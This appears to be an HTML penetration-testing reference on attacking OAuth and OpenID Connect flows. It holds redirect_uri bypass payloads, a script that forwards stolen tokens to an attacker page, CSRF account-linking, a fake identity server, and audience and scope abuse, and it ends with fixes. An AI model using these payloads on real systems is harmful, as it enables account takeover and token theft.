@@ -1,0 +1,267 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>OAuth and OpenID Connect — Reference</title>
+<style>
+:root{
+  --bg:#0a0e14; --panel:#0f1620; --panel2:#0c121b; --code:#070b11;
+  --border:#1c2838; --text:#c9d4df; --muted:#7f8c9b; --soft:#9fb0c0;
+  --accent:#2bd4a0; --accent-d:#1f8f5f; --amber:#e0a54a; --blue:#6cb6ff;
+  --sidebar:272px;
+}
+body.light{
+  --bg:#f5f7fa; --panel:#ffffff; --panel2:#eef1f5; --code:#f4f6f9;
+  --border:#d7dde4; --text:#1b232b; --muted:#5a6672; --soft:#36424e;
+  --accent:#0f8f5f; --accent-d:#0f8f5f; --amber:#b5771a; --blue:#1769c0;
+}
+*{box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{margin:0;background:var(--bg);color:var(--text);
+  font:15px/1.6 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;}
+code,pre{font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,"Liberation Mono",monospace}
+a{color:var(--accent);text-decoration:none} a:hover{text-decoration:underline}
+
+#sidebar{position:fixed;top:0;left:0;width:var(--sidebar);height:100vh;overflow-y:auto;
+  background:var(--panel2);border-right:1px solid var(--border);padding:16px 14px 40px;}
+#sidebar .brand{font-weight:700;font-size:16px;color:var(--text);margin:2px 6px}
+#sidebar .brand span{color:var(--accent)}
+#sidebar .tag{display:block;color:var(--muted);font-size:11px;margin:0 6px 12px}
+.toolbar{display:flex;gap:6px;margin:0 2px 10px}
+.toolbar button{flex:1;background:var(--code);border:1px solid var(--border);color:var(--soft);
+  border-radius:8px;padding:7px;font-size:12px;cursor:pointer}
+.toolbar button:hover{color:var(--accent);border-color:var(--accent-d)}
+#filter{width:100%;padding:8px 10px;margin:0 0 10px;border-radius:8px;border:1px solid var(--border);
+  background:var(--code);color:var(--text);font-size:13px;outline:none}
+#filter:focus{border-color:var(--accent-d)}
+.chips{display:flex;flex-wrap:wrap;gap:5px;margin:0 2px 12px}
+.chip{background:var(--code);border:1px solid var(--border);color:var(--muted);border-radius:20px;
+  padding:3px 10px;font-size:11.5px;cursor:pointer;user-select:none}
+.chip:hover{color:var(--text)}
+.chip.on{background:#10251d;color:var(--accent);border-color:var(--accent-d)}
+body.light .chip.on{background:#e3f3ec}
+#nav a{display:block;padding:5px 10px;border-radius:7px;color:var(--soft);font-size:13.5px;border-left:2px solid transparent}
+#nav a.sub{padding-left:22px;font-size:12.5px;color:var(--muted)}
+#nav a:hover{background:var(--panel);text-decoration:none;color:var(--text)}
+#nav a.active{background:#10251d;color:var(--accent);border-left-color:var(--accent)}
+body.light #nav a.active{background:#e3f3ec}
+#nav a.hidden{display:none}
+
+main{margin-left:var(--sidebar);max-width:1000px;padding:34px 48px 120px}
+.hero{border:1px solid var(--border);background:var(--panel);border-radius:14px;padding:22px 24px;margin-bottom:28px}
+.hero h1{margin:0 0 4px;font-size:26px;color:var(--text)}
+.hero .sub{color:var(--accent);font-weight:600;font-size:14px}
+.hero .meta{color:var(--muted);font-size:12.5px;margin-top:6px}
+
+h1:not(.title){font-size:21px;color:var(--text);margin:40px 0 14px;padding-bottom:9px;border-bottom:1px solid var(--border);scroll-margin-top:20px}
+h1:not(.title)::before{content:"";display:inline-block;width:9px;height:18px;background:var(--accent);border-radius:2px;margin-right:11px;vertical-align:-3px}
+h2{font-size:16px;color:var(--text);margin:26px 0 10px;scroll-margin-top:20px}
+h3{font-size:13.5px;color:var(--accent);margin:18px 0 8px;text-transform:uppercase;letter-spacing:.6px}
+strong{color:var(--text)}
+ul,ol{padding-left:22px} li{margin:4px 0}
+
+.codewrap{position:relative;margin:12px 0}
+pre{background:var(--code);border:1px solid var(--border);border-left:3px solid var(--accent-d);
+  border-radius:10px;padding:14px 16px;overflow-x:auto;margin:0;font-size:12.6px;line-height:1.55}
+pre code{color:var(--text);white-space:pre}
+.ln{display:block}
+.c-cmt{color:var(--muted)}
+.lbl-con{color:var(--accent);font-weight:700}
+.lbl-sin{color:var(--amber);font-weight:700}
+.lbl-alt{color:var(--blue);font-weight:700}
+:not(pre)>code{background:var(--panel2);color:var(--accent);padding:2px 6px;border-radius:5px;font-size:12.5px;border:1px solid var(--border)}
+.copy{position:absolute;top:8px;right:8px;background:var(--panel);color:var(--soft);border:1px solid var(--border);
+  border-radius:7px;font-size:11px;padding:4px 9px;cursor:pointer;opacity:.5;transition:.15s}
+.codewrap:hover .copy{opacity:1}
+.copy:hover,.copy.ok{color:var(--accent);border-color:var(--accent-d)}
+
+table{border-collapse:collapse;width:100%;margin:14px 0;font-size:12.5px;display:block;overflow-x:auto}
+th{background:var(--panel2);color:var(--text);text-align:left;padding:8px 10px;border:1px solid var(--border);white-space:nowrap}
+td{padding:7px 10px;border:1px solid var(--border);color:var(--soft);vertical-align:top}
+tr:nth-child(even) td{background:var(--panel2)}
+td code{white-space:nowrap}
+
+blockquote{border-left:4px solid var(--amber);background:var(--panel2);color:var(--text);margin:14px 0;padding:10px 16px;border-radius:0 10px 10px 0}
+blockquote strong{color:var(--amber)}
+
+/* filtro por motor */
+body[class*="eng-"] .ln[data-eng]{display:none}
+body.eng-mysql .ln[data-eng="mysql"],
+body.eng-postgres .ln[data-eng="postgres"],
+body.eng-mssql .ln[data-eng="mssql"],
+body.eng-oracle .ln[data-eng="oracle"],
+body.eng-sqlite .ln[data-eng="sqlite"]{display:block}
+body[class*="eng-"] .ln.blank{display:none}
+
+#top{position:fixed;right:22px;bottom:22px;background:var(--accent);color:#06281d;border:none;width:42px;height:42px;
+  border-radius:50%;font-size:18px;cursor:pointer;display:none;box-shadow:0 6px 18px rgba(0,0,0,.4)}
+#menu{display:none}
+
+@media(max-width:860px){
+  :root{--sidebar:0px}
+  #sidebar{transform:translateX(-100%);transition:.2s;z-index:50;width:260px;box-shadow:0 0 40px rgba(0,0,0,.6)}
+  #sidebar.open{transform:none}
+  main{margin-left:0;padding:70px 20px 100px}
+  #menu{display:block;position:fixed;top:12px;left:12px;z-index:60;background:var(--panel);border:1px solid var(--border);
+    color:var(--text);border-radius:9px;padding:8px 12px;font-size:14px;cursor:pointer}
+}
+</style>
+</head>
+<body>
+<button id="menu">☰ Contents</button>
+<aside id="sidebar">
+  <div class="brand">OAuth <span>&amp; OIDC</span></div>
+  <span class="tag">OAuth 2.0 and OpenID Connect reference · where the flow can be bent</span>
+  <div class="toolbar">
+    <button id="theme">☀ / ☾ Theme</button>
+  </div>
+  <input id="filter" type="text" placeholder="Filter sections…" autocomplete="off">
+  <nav id="nav"></nav>
+</aside>
+<main>
+  <div class="hero">
+    <h1>OAuth and OpenID Connect — Reference</h1>
+    <div class="sub">Three parties and a browser. Every arrow between them is a check somebody had to remember</div>
+  </div>
+  <div id="content">
+<p>A practical reference for testing <strong>OAuth 2.0 and OpenID Connect</strong> from the outside: the client application, the identity server and what travels between them. Use only on systems you are authorized to test.</p>
+<h1 id="workflow">Workflow</h1>
+<pre><code><span class="ln">1. Map it: /.well-known/openid-configuration, the "Sign in with..." link, the client's scripts.</span><span class="ln">2. For each client: which flow (response_type), which redirect_uri, is there state, is there PKCE.</span><span class="ln">3. redirect_uri: what does the server compare? Try it without an account, with prompt=none.</span><span class="ln">4. The callback: does it check state? Can a code or a token from elsewhere be fed to it?</span><span class="ln">5. Identity: what does the client use to decide who you are (sub, email, something the browser sends)?</span><span class="ln">6. Tokens: who were they made for (aud), what do they open (scope), can they be widened?</span><span class="ln">7. The server itself: registration, sign-up, consent, grants a client should not have.</span></code></pre>
+<h1 id="who-is-who">Who is who</h1>
+<table>
+<thead><tr><th>Piece</th><th>What it is</th></tr></thead>
+<tbody>
+<tr><td>Client</td><td>The application that wants to sign somebody in or use an API for them</td></tr>
+<tr><td>Identity server</td><td>Signs people in and hands out codes and tokens (authorization server, IdP)</td></tr>
+<tr><td><code>client_id</code> · <code>client_secret</code></td><td>The application's name (public) and its password (never in a browser or a phone)</td></tr>
+<tr><td><code>redirect_uri</code></td><td>Where the browser is sent back, with the code or the token</td></tr>
+<tr><td><code>state</code></td><td>A random value tied to the browser that started: the answer has to bring it back</td></tr>
+<tr><td><code>code</code></td><td>Short-lived, single use. The client exchanges it for tokens, with its secret</td></tr>
+<tr><td><code>access_token</code></td><td>Opens the API. <code>id_token</code> (a JWT) says who signed in. <code>refresh_token</code> gets new ones</td></tr>
+<tr><td><code>scope</code></td><td>What the token may do. <code>openid</code> asks for an identity</td></tr>
+</tbody>
+</table>
+<pre><code><span class="ln">browser  -&gt;  GET /authorize?response_type=code&amp;client_id=X&amp;redirect_uri=R&amp;scope=openid&amp;state=S</span><span class="ln">browser  &lt;-  302 R?code=C&amp;state=S</span><span class="ln">client   -&gt;  POST /token   grant_type=authorization_code&amp;code=C&amp;redirect_uri=R&amp;client_secret=...</span><span class="ln">client   &lt;-  {"access_token": ..., "id_token": ..., "refresh_token": ...}</span></code></pre>
+<table>
+<thead><tr><th><code>response_type</code></th><th>What comes back, and where</th><th>Usual weakness</th></tr></thead>
+<tbody>
+<tr><td><code>code</code></td><td>a code, in the query</td><td><code>redirect_uri</code>, <code>state</code>, PKCE</td></tr>
+<tr><td><code>token</code></td><td>an access token, after the <code>#</code></td><td>anything that forwards a visitor: the fragment travels with the redirect</td></tr>
+<tr><td><code>id_token</code></td><td>a signed identity, after the <code>#</code></td><td>who it was made for is rarely checked</td></tr>
+</tbody>
+</table>
+<h1 id="secrets">Secrets and grants</h1>
+<pre><code><span class="ln"><span class="c-cmt"># everything the server offers</span></span><span class="ln">curl -s https://id.example/.well-known/openid-configuration</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># a client_secret found in a script, a repository or an .env makes you that application</span></span><span class="ln">curl -s https://id.example/token -d grant_type=client_credentials -d client_id=X -d client_secret=S -d scope=...</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># the same with HTTP Basic</span></span><span class="ln">curl -s https://id.example/token -u 'X:S' -d grant_type=client_credentials</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># passwords without a login page, if the grant is enabled</span></span><span class="ln">curl -s https://id.example/token -d grant_type=password -d client_id=X -d username=... -d password=...</span></code></pre>
+<p>Ask for every scope the server lists, one at a time. The application that leaked the secret uses one; it is often allowed more.</p>
+<h1 id="redirect-uri">redirect_uri</h1>
+<p>The whole flow rests on the code or the token going back to the client and nowhere else. What matters is <strong>how the server compares</strong> the address it is given with the one registered. It can be tested without an account: with <code>prompt=none</code> the server answers at once, with a redirect if the address is accepted and an error page if it is not.</p>
+<table>
+<thead><tr><th>The server accepts</th><th>So it compares</th><th>Try</th></tr></thead>
+<tbody>
+<tr><td>anything</td><td>nothing</td><td>your own address</td></tr>
+<tr><td>another path and another port, not another host</td><td>that it <strong>starts with</strong> <code>https://app.example</code></td><td><code>https://app.example@evil.example/</code> · <code>https://app.example.evil.example/</code></td></tr>
+<tr><td>a subdomain</td><td>that the host <strong>ends with</strong> <code>app.example</code></td><td><code>https://evilapp.example/</code> · a subdomain you can write to</td></tr>
+<tr><td>your address if the right one is somewhere in it</td><td>that it <strong>contains</strong> it</td><td><code>https://evil.example/?https://app.example/callback</code></td></tr>
+<tr><td>any path on the right host</td><td>the host, or a prefix with the slash</td><td>a page <strong>on the client</strong> that passes visitors on: an open redirect, an XSS, a page that loads your image</td></tr>
+<tr><td>only the right one, but two are allowed</td><td>one, and uses the other</td><td><code>&amp;redirect_uri=RIGHT&amp;redirect_uri=MINE</code>, in both orders</td></tr>
+<tr><td>only the right one</td><td>all of it</td><td>nothing here: look at state, identity and audience</td></tr>
+</tbody>
+</table>
+<pre><code><span class="ln"><span class="c-cmt"># the victim only has to open this while signed in at the identity server</span></span><span class="ln">https://id.example/authorize?response_type=code&amp;client_id=X&amp;scope=openid&amp;state=x&amp;redirect_uri=https%3A%2F%2Fapp.example%40evil.example%2Fin</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># tokens come back after the #, which no server sees: a page of yours passes it on</span></span><span class="ln">&lt;script&gt;if (location.hash) fetch('/caught?' + location.hash.slice(1))&lt;/script&gt;</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># an open redirect on the client keeps the fragment: the token follows the visitor</span></span><span class="ln">redirect_uri=https://app.example/out?to=https://evil.example/catch        (URL-encoded)</span></code></pre>
+<p><strong>Using a stolen code.</strong> The client holds the secret, so let the client redeem it: start a sign-in of your own to get a <code>state</code> that belongs to your browser, stop before the callback, and open the callback with the victim's code and your state. If the server ties a code to the <code>redirect_uri</code> it was issued for, this fails (<code>redirect_uri mismatch</code>), and the code has to be issued with the right address: back to the last rows of the table. A <strong>public</strong> client has no secret, so its codes can be redeemed by anybody; PKCE is what stops that.</p>
+<h1 id="state">state</h1>
+<p><code>state</code> ties the answer to the browser that asked. Without it, a callback is a link that anybody can be sent to.</p>
+<pre><code><span class="ln"><span class="c-cmt"># does it check? each try uses up a code of yours</span></span><span class="ln">/callback?code=MINE&amp;state=wrong        /callback?code=MINE&amp;state=        /callback?code=MINE</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># linking: start linking YOUR identity, stop at the redirect, and have the victim open it</span></span><span class="ln">curl -s -o /dev/null -w '%{redirect_url}' -b my-idp-cookies 'https://id.example/authorize?response_type=code&amp;client_id=X&amp;scope=openid&amp;redirect_uri=https://app.example/link/callback'</span><span class="ln">&lt;script&gt;location = 'https://app.example/link/callback?code=MINE'&lt;/script&gt;</span></code></pre>
+<p>The victim's account is now linked to your identity: sign in with it. Where there is no linking, the same request signs the victim in to <strong>your</strong> account, and what they save there is yours to read.</p>
+<h1 id="identity">Who are you, according to the client</h1>
+<table>
+<thead><tr><th>The client decides by</th><th>Wrong when</th><th>Try</th></tr></thead>
+<tbody>
+<tr><td>an email or user name <strong>sent by the browser</strong>, next to a token</td><td>the server only checks that the token is real</td><td>your token, their email</td></tr>
+<tr><td>the <code>email</code> claim</td><td>the identity server does not verify addresses</td><td>create an account there with their address; look for <code>email_verified: false</code></td></tr>
+<tr><td>the <code>email</code> claim</td><td>the address can be changed at the identity server</td><td>change yours to theirs</td></tr>
+<tr><td><code>sub</code></td><td>rarely</td><td>the right thing to use: go for the token or the code instead</td></tr>
+</tbody>
+</table>
+<pre><code><span class="ln">POST /authenticate   {"email": "admin@app.example", "token": "&lt;my own valid token&gt;"}</span></code></pre>
+<h1 id="scopes">Scopes</h1>
+<pre><code><span class="ln"><span class="c-cmt"># ask for more at every step where a scope can be named</span></span><span class="ln">/authorize?...&amp;scope=openid%20admin</span><span class="ln">POST /token   grant_type=authorization_code&amp;code=C&amp;scope=admin</span><span class="ln">POST /token   grant_type=refresh_token&amp;refresh_token=R&amp;scope=admin</span><span class="ln">POST /token   grant_type=client_credentials&amp;client_id=X&amp;client_secret=S&amp;scope=admin</span></code></pre>
+<p>A refreshed token should never carry more than the person agreed to. <code>insufficient_scope</code> from the API names the scope it wants.</p>
+<h1 id="issuer">The client picks the identity server</h1>
+<p>"Sign in with your organisation", an <code>issuer</code> or <code>discovery_url</code> field, a setting an administrator of one tenant can change: the client reads the configuration from an address and believes what that server says.</p>
+<pre><code><span class="ln">/.well-known/openid-configuration     {"issuer": "https://evil.example", "authorization_endpoint": ".../authorize",</span><span class="ln">                                       "token_endpoint": ".../token", "userinfo_endpoint": ".../userinfo"}</span><span class="ln">/authorize                            a page that goes back to redirect_uri with any code and the state it was given</span><span class="ln">/token                                {"access_token": "anything", "token_type": "Bearer"}</span><span class="ln">/userinfo                             {"sub": "1", "email": "admin@app.example", "email_verified": true}</span></code></pre>
+<p>The <code>issuer</code> in the document has to be the address you gave, to the letter. Two things come with it for free: the request is made by the client's <strong>server</strong> (SSRF: try internal addresses), and the client sends its <code>client_secret</code> to your token endpoint.</p>
+<h1 id="audience">A token made for somebody else</h1>
+<p>An ID token says who signed in (<code>sub</code>), who signed it (<code>iss</code>) and <strong>which application it was made for</strong> (<code>aud</code>). A client that checks the signature and not <code>aud</code> accepts tokens made for any other application of the same server, including one of yours.</p>
+<pre><code><span class="ln"><span class="c-cmt"># 1. an application of your own</span></span><span class="ln">curl -s https://id.example/register -H 'Content-Type: application/json' -d '{"client_name": "x", "redirect_uris": ["https://evil.example/catch"]}'</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># 2. the victim signs in to it (no screen if signing in alone needs no consent)</span></span><span class="ln">https://id.example/authorize?response_type=id_token&amp;client_id=MINE&amp;scope=openid&amp;nonce=n&amp;redirect_uri=https%3A%2F%2Fevil.example%2Fcatch</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># 3. their token, at the other client</span></span><span class="ln">POST /authenticate   {"id_token": "&lt;the victim's, aud: MINE&gt;"}</span></code></pre>
+<p>The same goes for access tokens sent to a client that asks the identity server "is this token valid?" and not "was it issued to me?". Look at a token before using it: <code>cut -d. -f2 | base64 --decode</code>.</p>
+<h1 id="code">The code</h1>
+<table>
+<thead><tr><th>Check</th><th>Missing when</th></tr></thead>
+<tbody>
+<tr><td>single use</td><td>the same code is accepted twice</td></tr>
+<tr><td>tied to the client</td><td>a code issued to one <code>client_id</code> is redeemed by another</td></tr>
+<tr><td>tied to <code>redirect_uri</code></td><td>redeemed with another address than the one it was issued for</td></tr>
+<tr><td>PKCE</td><td>a public client redeems without <code>code_verifier</code>, or accepts <code>code_challenge_method=plain</code></td></tr>
+<tr><td>short life</td><td>still good after ten minutes</td></tr>
+</tbody>
+</table>
+<p>With PKCE in place and a <code>redirect_uri</code> you control, do not fight it: send the victim <strong>your</strong> link, with your <code>code_challenge</code> and your <code>state</code>, and only change the address.</p>
+<h1 id="reporting-and-fixing">Reporting and fixing</h1>
+<p>Report the account that was entered or the data that was read, with the link the victim had to open and the checks that were missing.</p>
+<ul>
+<li>**Compare <code>redirect_uri</code> exactly**, as a whole string, against a list. No prefixes, no patterns, no open redirects on the callback's host.</li>
+<li><code>state</code> on every flow, tied to the session, checked before anything else. PKCE for every client, public or not.</li>
+<li>Tie a code to its client and its <code>redirect_uri</code>, and let it be used once.</li>
+<li>The client decides who somebody is from <code>sub</code> and <code>iss</code>, read from a token it validated itself: signature, <code>iss</code>, **<code>aud</code>**, <code>exp</code>, <code>nonce</code>.</li>
+<li>Never trust <code>email</code> without <code>email_verified</code>, and never an identity the browser sends.</li>
+<li>A refreshed token gets the scopes of the grant or fewer.</li>
+<li>No secrets in browsers or phones: public clients, with PKCE. Give each client only the grants and scopes it uses.</li>
+<li>A fixed list of identity servers. If tenants bring their own, an identity from one tenant's server is only valid inside that tenant.</li>
+<li>Registration of clients behind a review, and consent for every client that is not yours.</li>
+</ul>
+  </div>
+</main>
+<button id="top" title="Top">↑</button>
+<script>
+const content=document.getElementById('content'), nav=document.getElementById('nav');
+const heads=[...content.querySelectorAll('h1,h2')];
+heads.forEach(h=>{const a=document.createElement('a');a.href='#'+h.id;a.textContent=h.textContent;
+  if(h.tagName==='H2')a.className='sub';a.dataset.id=h.id;nav.appendChild(a);});
+const links=[...nav.querySelectorAll('a')], byId={}; links.forEach(l=>byId[l.dataset.id]=l);
+const io=new IntersectionObserver(es=>es.forEach(e=>{if(e.isIntersecting){
+  links.forEach(l=>l.classList.remove('active'));const l=byId[e.target.id];
+  if(l){l.classList.add('active');l.scrollIntoView({block:'nearest'});}}}),
+  {rootMargin:'-10% 0px -80% 0px'});
+heads.forEach(h=>io.observe(h));
+
+content.querySelectorAll('pre').forEach(pre=>{
+  const w=document.createElement('div');w.className='codewrap';
+  pre.parentNode.insertBefore(w,pre);w.appendChild(pre);
+  const b=document.createElement('button');b.className='copy';b.textContent='copy';
+  b.onclick=()=>{navigator.clipboard.writeText(pre.innerText).then(()=>{
+    b.textContent='copied';b.classList.add('ok');
+    setTimeout(()=>{b.textContent='copy';b.classList.remove('ok');},1200);}).catch(()=>{});};
+  w.appendChild(b);});
+
+const f=document.getElementById('filter');
+f.addEventListener('input',()=>{const q=f.value.trim().toLowerCase();
+  links.forEach(l=>l.classList.toggle('hidden', q && !l.textContent.toLowerCase().includes(q)));});
+
+const KEY='websec-reference-theme';
+try{if(localStorage.getItem(KEY)==='light')document.body.classList.add('light');}catch(_){}
+document.getElementById('theme').onclick=()=>{
+  document.body.classList.toggle('light');
+  try{localStorage.setItem(KEY, document.body.classList.contains('light')?'light':'dark');}catch(_){}
+};
+
+const topBtn=document.getElementById('top');
+addEventListener('scroll',()=>{topBtn.style.display=scrollY>500?'block':'none';});
+topBtn.onclick=()=>scrollTo({top:0,behavior:'smooth'});
+const menu=document.getElementById('menu'), sb=document.getElementById('sidebar');
+menu.onclick=()=>sb.classList.toggle('open');
+nav.addEventListener('click',e=>{if(e.target.tagName==='A')sb.classList.remove('open');});
+</script>
+</body>
+</html>
